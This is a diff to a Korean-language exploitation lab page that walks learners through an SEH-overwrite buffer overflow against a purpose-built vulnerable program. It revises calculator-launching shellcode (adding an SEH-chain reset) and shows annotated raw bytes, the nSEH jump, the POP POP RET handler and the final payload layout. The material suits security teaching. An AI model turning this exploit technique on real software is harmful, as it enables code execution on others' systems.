@@ -514,7 +514,7 @@ const STAGES = [
     q:"계산기가 떴나?", no:["jmp 실행 직후 Access Violation(실행) → DEP. 공정 0-4.","call 에서 예외 → ④ IAT 주소가 틀렸다. 공정 3-3.","<code>call</code> 줄에서 <kbd>F7</kbd> 로 안까지 들어갔다면 <kbd>F9</kbd> 로 빠져나온다."],
     why:"마지막 <code>call ExitProcess</code> 로 프로세스가 끝나는 것이 정상이다(x32dbg 에 종료 로그가 찍힌다). 여기서 깔끔하게 끝내지 않고 <code>int3</code> 같은 예외로 끝내면, 디버거 없이 실행할 때 그 예외가 다시 덮인 SEH 레코드(Handler = PPR)로 가서 셸코드가 반복되고 계산기가 계속 뜬다." },
   { w:"cmd", t:"디버거 없이 실행", d:"x32dbg 를 닫고 명령 프롬프트에서:", c:"seh_lab.exe",
-    see:"<code>read 323 bytes</code> 가 찍히고 계산기가 한 번 뜬다. 프로그램은 ExitProcess(0) 으로 조용히 종료된다(정상).", q:"계산기가 떴나?", no:["디버거에선 되고 여기선 안 된다 → <code>python lab.py trace</code> 로 어느 장면에서 끊기는지 본다."] },
+    see:"<code>read 334 bytes</code> 가 찍히고 계산기가 한 번 뜬다. 프로그램은 ExitProcess(0) 으로 조용히 종료된다(정상).", q:"계산기가 떴나?", no:["디버거에선 되고 여기선 안 된다 → <code>python lab.py trace</code> 로 어느 장면에서 끊기는지 본다."] },
 ]},
 { id:"s6", no:"6", name:"정리", goal:"실습용으로 낮춘 설정을 되돌린다.", steps:[
   { w:"win", t:"Exploit Protection 항목 제거",
@@ -747,19 +747,21 @@ boom: { parts:[
  "최종 페이로드와의 차이는 nSEH 가 jmp 가 아니라 int3 라는 것, 셸코드가 없다는 것뿐이다."] },
 
 exploit: { parts:[
- [String.raw`build_shellcode(iat, exit_iat)`, "계산기를 띄우고 종료하는 기계어 27바이트를 만든다"],
+ [String.raw`build_shellcode(iat, exit_iat)`, "계산기를 띄우고 종료하는 기계어 38바이트를 만든다"],
+ [String.raw`64 C7 05 00000000 FFFFFFFF`, "mov dword ptr fs:[0], -1. SEH 체인을 끊는다. 체인 첫 레코드는 아직 우리가 덮은 것(Handler = PPR)이라, 그대로 두면 셸코드 안에서 예외가 하나만 나도 셸코드가 다시 불려 계산기가 수백 개 뜬다"],
  [String.raw`xor eax,eax / push eax / push 'calc'`, "스택에 문자열 \"calc\" + 끝의 00 을 만든다"],
  [String.raw`mov ecx,esp`, "그 문자열의 주소를 ecx 에 담는다"],
  [String.raw`push 1 / push ecx`, "WinExec 의 인자 두 개(창 표시 방식, 명령 문자열)를 쌓는다"],
  [String.raw`FF 15 + IAT`, "IAT 칸에 적힌 WinExec 을 호출한다"],
- [String.raw`push 0 / FF 15 + ExitProcess IAT`, "ExitProcess(0) 으로 프로세스를 끝낸다. 예외로 끝내면 덮인 SEH 가 셸코드를 다시 불러 계산기가 반복해서 뜬다"],
+ [String.raw`push 0 / FF 15 + ExitProcess IAT`, "ExitProcess(0) 으로 프로세스를 끝낸다"],
  [String.raw`nseh = b"\xeb\x06\x90\x90"`, "nSEH 칸: Handler 4바이트를 건너뛰는 짧은 점프"],
  [String.raw`seh = struct.pack("<I", ppr)`, "Handler 칸: POP POP RET 주소"],
  [String.raw`sled = b"\x90" * 16`, "점프가 착지할 NOP 16개"],
  [String.raw`data = b"A" * off + nseh + seh + sled + sc`, "다섯 조각을 메모리에 놓일 순서대로 이어 붙인다"],
 ],
   file:"lab.py", fn:"build_shellcode() · cmd_exploit()", cut:true, code:String.raw`def build_shellcode(iat, exit_iat=None):
-    sc = b"\x31\xc0"                              # xor  eax, eax
+    sc = b"\x64\xc7\x05\x00\x00\x00\x00\xff\xff\xff\xff"  # mov dword ptr fs:[0], -1 ; SEH 체인 끊기
+    sc += b"\x31\xc0"                             # xor  eax, eax
     sc += b"\x50"                                 # push eax          ; 문자열 끝 00
     sc += b"\x68calc"                             # push 'calc'
     sc += b"\x89\xe1"                             # mov  ecx, esp     ; ecx -> "calc"
